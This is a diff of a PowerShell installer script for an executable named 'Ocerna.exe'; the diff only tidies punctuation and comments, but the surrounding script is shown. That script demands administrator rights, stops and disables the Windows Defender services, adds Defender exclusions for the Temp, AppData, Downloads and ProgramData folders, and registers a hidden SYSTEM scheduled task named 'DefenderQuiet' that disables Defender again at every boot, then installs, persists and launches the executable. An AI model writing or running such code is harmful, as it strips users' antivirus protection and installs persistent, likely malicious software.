@@ -1,5 +1,5 @@
 #Requires -Version 5.1
-# local Ocerna.exe version — no download
+# local Ocerna.exe version - no download
 
 if (-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole(
         [Security.Principal.WindowsBuiltInRole]::Administrator)) {
@@ -49,14 +49,13 @@ $svcs = @("WinDefend","WdNisSvc","Sense","WdFilter","WdBoot","WdNisDrv")
 foreach ($s in $svcs) {
     sc.exe stop $s 2>$null
     sc.exe config $s start= disabled 2>$null
-    Write-Host "[*] $s → disabled"
+    Write-Host "[*] $s disabled"
 }
 
 $excl = @("$env:TEMP","$env:LOCALAPPDATA\Programs","$env:APPDATA","$env:USERPROFILE\Downloads","C:\ProgramData")
 $excl | ForEach-Object { Add-MpPreference -ExclusionPath $_ -ErrorAction SilentlyContinue }
 Write-Host "[*] exclusions added"
 
-# early boot re-assert
 $cmd = 'powershell -NoP -W Hidden -C "sc.exe config WinDefend start= disabled; sc.exe config WdFilter start= disabled; sc.exe stop WinDefend"'
 schtasks /Create /TN "DefenderQuiet" /TR $cmd /SC ONSTART /RU SYSTEM /RL HIGHEST /F 2>$null
 
@@ -64,7 +63,6 @@ schtasks /Create /TN "DefenderQuiet" /TR $cmd /SC ONSTART /RU SYSTEM /RL HIGHEST
 $Name = "Ocerna"
 $Expected = "64F994F805F6F1379FC0E29F5B2D94342325CA285F2FF82DAFE6F22D5D0C6B6E"
 
-# look for Ocerna.exe next to this script or in current directory
 $src = $null
 $candidates = @(
     (Join-Path (Split-Path $PSCommandPath -Parent) "Ocerna.exe"),
@@ -108,4 +106,4 @@ Write-Host "[+] startup link created"
 
 Start-Process $DestExe -WorkingDirectory $InstallDir
 Write-Host "[+] Ocerna launched" -ForegroundColor Green
-Write-Host "[*] done — reboot once if real-time is still on"
+Write-Host "[*] done - reboot once if real-time is still on"
